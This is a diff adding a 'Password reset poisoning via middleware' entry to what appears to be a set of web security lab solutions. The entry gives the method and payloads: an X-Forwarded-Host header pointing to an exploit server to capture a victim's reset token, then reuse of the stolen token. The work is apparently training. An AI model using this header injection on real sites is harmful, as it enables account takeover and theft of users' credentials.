@@ -94,3 +94,23 @@ GET /files/avatars/polyglot.php
 ```
 
 ---
+
+## Authentication vulnerabilities
+
+### Password reset poisoning via middleware
+
+**Methodology:** The reset link is built from the `X-Forwarded-Host` header, so add it pointing to the exploit server in the `POST /forgot-password` request with `username=carlos`. The victim's reset token lands in the exploit server access log; replay it in the real reset link to set a new password.
+
+**Payload(s):**
+
+In `POST /forgot-password` (with `username=carlos`):
+```
+X-Forwarded-Host: YOUR-EXPLOIT-SERVER-ID.exploit-server.net
+```
+
+Use stolen token in the legit reset link:
+```
+temp-forgot-password-token=STOLEN-TOKEN
+```
+
+---
